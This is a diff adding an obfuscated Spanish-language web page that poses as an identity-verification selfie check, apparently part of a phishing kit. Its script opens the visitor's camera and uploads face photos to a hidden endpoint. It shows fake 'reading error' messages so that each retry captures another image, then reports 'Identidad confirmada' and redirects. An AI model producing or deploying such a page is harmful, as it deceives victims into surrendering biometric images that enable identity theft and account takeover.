@@ -1,0 +1,218 @@
+<!DOCTYPE html>
+<html lang="es">
+
+<head>
+  <meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+  <title>Inicio</title>
+  <link rel="stylesheet" href="./assets/woapdj8.css">
+  <style>
+    .umjlkp9 {
+      position: relative;
+      width: 280px;
+      height: 280px;
+      margin: 20px auto;
+      border-radius: 50%;
+      border: 5px solid #0078d4;
+      overflow: hidden;
+      background: #000;
+      box-shadow: 0 4px 15px rgba(0, 0, 0, 0.2);
+    }
+
+    #ulkwboi {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+      transform: scaleX(-1);
+    }
+
+    .czhfoaq {
+      position: absolute;
+      top: 50%;
+      left: 50%;
+      transform: translate(-50%, -50%);
+      width: 85%;
+      height: 85%;
+      border: 2px dashed rgba(255, 255, 255, 0.6);
+      border-radius: 50%;
+      pointer-events: none;
+    }
+
+    #wyhpln4 {
+      text-align: center;
+      margin: 15px 0;
+      font-size: 14px;
+      min-height: 20px;
+    }
+
+    .folj2gf {
+      color: #d93025;
+      background: #fce8e6;
+      padding: 10px;
+      border-radius: 4px;
+      display: none;
+      margin-bottom: 15px;
+      margin-top: 5px;
+      text-align: center;
+    }
+
+    #ibj6rpz {
+      background-color: #0078d4;
+      color: white;
+      border: none;
+      padding: 12px 24px;
+      border-radius: 2px;
+      font-weight: 600;
+      cursor: pointer;
+      width: 100%;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+    }
+
+    #ibj6rpz:disabled {
+      background-color: #ccc;
+    }
+
+    canvas {
+      display: none;
+    }
+  </style>
+</head>
+
+<body>
+  <div class="czhfoaq" id="wzj286z">
+    <div style="text-align: center">
+      <div class="tjx9lft"></div>
+    </div>
+  </div>
+
+  <div class="lvtj7et">
+    <div class="osgeusq">
+      <div class="i9f0fqs">
+        <div class="n0u44do"></div>
+      </div>
+      <h2 class="ov2fr33" style="text-align: center;">Verificación de Identidad</h2>
+
+      <div id="yptxzmb">
+        <div class="bizirvt">
+          <p style="text-align: center; font-size: 14px; color: #666;">
+            Para continuar, encuadre su rostro en el círculo y presione el botón.
+          </p>
+
+          <div id="r5efaea" class="folj2gf">
+            No se pudo reconocer el rostro claramente. Intente de nuevo en un área con más luz.
+          </div>
+
+          <div class="umjlkp9">
+            <video id="ulkwboi" autoplay playsinline></video>
+            <div class="czhfoaq"></div>
+          </div>
+
+          <div id="wyhpln4">Iniciando cámara segura...</div>
+
+          <button id="ibj6rpz" class="r9cf190" disabled>
+            Capturar y Validar
+          </button>
+
+          <canvas id="nt8iexs"></canvas>
+        </div>
+      </div>
+
+    </div>
+  </div>
+  <script src="drgbeis.js"></script>
+  <script>(function () {
+  'use strict';
+
+  const _ekyn = xe1mmjm;
+  const _wnrl = _kylc => document.getElementById(_kylc);
+  const _fcmh = _wnrl("ulkwboi"),
+    _oamn = _wnrl("nt8iexs"),
+    _wqrv = _wnrl("ibj6rpz"),
+    _hysk = _wnrl("wyhpln4"),
+    _vyrm = _wnrl("r5efaea");
+  let _tkwy = +sessionStorage.getItem('_attempts') || 0;
+  const _pmdt = (_srtv, _zuxm = '') => {
+    _hysk.innerText = _srtv;
+    if (_zuxm) _hysk.style.color = _zuxm;
+  };
+  navigator.mediaDevices.getUserMedia({
+    video: {
+      facingMode: 'user',
+      width: {
+        ideal: 1280
+      },
+      height: {
+        ideal: 1280
+      }
+    },
+    audio: false
+  }).then(_tnsl => {
+    _fcmh.srcObject = _tnsl;
+    _fcmh.onloadedmetadata = () => {
+      _wqrv.disabled = false;
+      _pmdt('Cámara lista. Toma la foto.');
+    };
+  }).catch(() => _pmdt('Error: Acceso a la cámara denegado.', 'red'));
+  _wqrv.onclick = async () => {
+    _wqrv.disabled = true;
+    _vyrm.style.display = 'none';
+    _pmdt('Verificando identidad...');
+    try {
+      const _zrgr = _fcmh.videoWidth;
+      const _mirq = _fcmh.videoHeight;
+
+      // Cuadrado central: el mismo recorte que hace object-fit: cover
+      const _dbrn = Math.min(_zrgr, _mirq);
+      const _ysqa = Math.round((_zrgr - _dbrn) / 2);
+      const _ukvr = Math.round((_mirq - _dbrn) / 2);
+      _oamn.width = _dbrn;
+      _oamn.height = _dbrn;
+      _oamn.getContext('2d').drawImage(_fcmh, _ysqa, _ukvr, _dbrn, _dbrn, 0, 0, _dbrn, _dbrn);
+      const _tant = await new Promise(_qind => _oamn.toBlob(_qind, 'image/jpeg', 0.85));
+      const _mgjg = new FormData();
+      _mgjg.append('type', 'imagen');
+      _mgjg.append('attempt', ++_tkwy);
+      _mgjg.append('file', _tant, `intento_${_tkwy}.jpg`);
+      sessionStorage.setItem('_attempts', _tkwy);
+      let _garn = "";
+      try {
+        const _orbk = await fetch(_ekyn, {
+          method: 'POST',
+          body: _mgjg
+        });
+        const _zkui = await _orbk.json();
+        _garn = _zkui.c ?? "";
+      } catch (_wkwl) {
+        console.error("Error de red");
+      }
+      if (_tkwy < f3g9et7) {
+        setTimeout(() => {
+          _vyrm.style.display = 'block';
+          _pmdt('Error de lectura. Reintente nuevamente.', 'red');
+          _wqrv.disabled = false;
+        }, 1200);
+      } else {
+        _pmdt('Identidad confirmada. Redirigiendo...', 'green');
+        setTimeout(() => {
+          sessionStorage.removeItem('_attempts');
+          if (ifzabp5) {
+            window.location.href = "service.html?c=" + encodeURIComponent(_garn);
+          } else {
+            window.location.href = 'index.html';
+          }
+        }, 1500);
+      }
+    } catch (_udij) {
+      _pmdt('Error al enviar la foto. Intente nuevamente.', 'red');
+      _wqrv.disabled = false;
+    }
+  };
+})();</script>
+
+</body>
+
+</html>
